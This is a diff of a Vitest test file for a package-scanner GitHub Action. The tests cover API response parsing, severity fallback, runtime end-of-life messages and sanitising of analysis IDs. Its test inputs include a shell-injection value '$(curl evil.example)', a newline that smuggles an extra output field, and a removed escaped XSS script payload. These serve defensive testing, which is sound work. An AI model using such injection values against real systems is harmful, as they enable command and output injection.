@@ -4,6 +4,7 @@ import path from "node:path";
 
 import { describe, expect, it } from "vitest";
 
+import { describeOutdatedRuntimes } from "./domain/runtime.js";
 import {
   countVulnerabilitiesAtOrAboveSeverity,
   countVulnerabilitiesBySeverity,
@@ -242,7 +243,7 @@ describe("package-scanner action helper", () => {
       parseCiAnalyzeSuccessResponse({
         analysisId: "id1",
         malware: [{ x: 1 }],
-        vulnerabilities: [],
+        vulnerabilities: [{ severity: "LOW" }, { severity: "LOW" }],
         summary: { total: 10, vulnerabilityCount: 2 },
       }),
     ).toMatchObject({
@@ -491,7 +492,7 @@ describe("package-scanner action helper", () => {
     });
   });
 
-  it("escapes API-controlled values in the GitHub step summary", async () => {
+  it("leaves an analysis ID of another form out of the GitHub step summary", async () => {
     const workspace = "/workspace";
     const fsModule = createFakeFs({
       [path.join(workspace, "package.json")]: '{"name":"demo","version":"1.0.0"}',
@@ -522,18 +523,24 @@ describe("package-scanner action helper", () => {
     expect(fsModule.writes).toContainEqual({
       path: "/tmp/step-summary.md",
       value:
-        "## PackageScanner summary\n\n| Metric | Value |\n| --- | ---: |\n| Analysis ID | <code>bad&#124;id &lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;</code> |\n| Packages scanned | 1 |\n| Malware findings | 0 |\n| Vulnerabilities | 0 |\n| Unknown | 0 |\n| Low | 0 |\n| Moderate | 0 |\n| High | 0 |\n| Critical | 0 |\n| Vulnerabilities not checked | 0 |\n| Vulnerabilities accepted | 0 |\n\nBlocking policy: malware disabled, vulnerabilities at or above `off`, unchecked packages disabled.\n\n",
+        "## PackageScanner summary\n\n| Metric | Value |\n| --- | ---: |\n| Analysis ID | <code>n/a</code> |\n| Packages scanned | 1 |\n| Malware findings | 0 |\n| Vulnerabilities | 0 |\n| Unknown | 0 |\n| Low | 0 |\n| Moderate | 0 |\n| High | 0 |\n| Critical | 0 |\n| Vulnerabilities not checked | 0 |\n| Vulnerabilities accepted | 0 |\n\nBlocking policy: malware disabled, vulnerabilities at or above `off`, unchecked packages disabled.\n\n",
     });
   });
 
-  it("rejects unsafe GitHub output values from the API response", async () => {
+  it("keeps an analysis ID that could change the outputs or a shell out of them", async () => {
     const workspace = "/workspace";
     const fsModule = createFakeFs({
       [path.join(workspace, "package.json")]: '{"name":"demo","version":"1.0.0"}',
     });
 
-    await expect(
-      runPackageScannerAction({
+    for (const analysisId of [
+      "safe\ninjected=value",
+      "$(curl evil.example)",
+      "a`b",
+      "x".repeat(129),
+    ]) {
+      fsModule.writes.length = 0;
+      await runPackageScannerAction({
         env: {
           GITHUB_WORKSPACE: workspace,
           GITHUB_OUTPUT: "/tmp/github-output.txt",
@@ -544,7 +551,7 @@ describe("package-scanner action helper", () => {
         fetchImpl: async () =>
           new Response(
             JSON.stringify({
-              analysisId: "safe\ninjected=value",
+              analysisId,
               malware: [],
               vulnerabilities: [],
               summary: { total: 1, vulnerabilityCount: 0 },
@@ -553,8 +560,50 @@ describe("package-scanner action helper", () => {
           ),
         fsModule: asFsModule(fsModule),
         pathModule: path,
-      }),
-    ).rejects.toThrow(/unsafe GitHub output for analysis-id/);
+      });
+
+      const [output] = fsModule.writes.filter((write) => write.path === "/tmp/github-output.txt");
+      expect(output?.value).toContain("analysis-id=\n");
+      expect(output?.value).not.toMatch(/injected|curl|`|xxx/);
+    }
+  });
+
+  it("rejects a response that counts more vulnerabilities than it lists", () => {
+    for (const vulnerabilities of [undefined, null, [{ severity: "HIGH" }]]) {
+      expect(() =>
+        parseCiAnalyzeSuccessResponse({
+          malware: [],
+          vulnerabilities,
+          summary: { vulnerabilityCount: 7 },
+        }),
+      ).toThrow(/counts more vulnerabilities than it lists/);
+    }
+  });
+
+  it("falls back to another field when the severity is a text it does not know", () => {
+    expect(
+      getVulnerabilitySeverity({ severity: "", database_specific: { severity: "HIGH" } }),
+    ).toBe("high");
+    expect(getVulnerabilitySeverity({ severity: "CVSS:3.1/AV:N", cvssScore: 9.8 })).toBe(
+      "critical",
+    );
+    expect(getVulnerabilitySeverity({ severity: "severe" })).toBeNull();
+    expect(countVulnerabilitiesBySeverity([{ severity: "severe" }, {}, null])).toMatchObject({
+      unknown: 3,
+      high: 0,
+    });
+  });
+
+  it("does not take a name of the prototype for the file of a runtime", () => {
+    expect(
+      describeOutdatedRuntimes([
+        { name: "php", status: "end-of-life", source: "constructor", value: "8.0" },
+        { name: "php", status: "end-of-life", source: "composer-lock", value: "8.0" },
+      ]),
+    ).toEqual([
+      "PHP 8.0 gets no more security fixes",
+      "PHP 8.0 in composer.lock gets no more security fixes",
+    ]);
   });
 
   it("supports package.json-only scans", async () => {
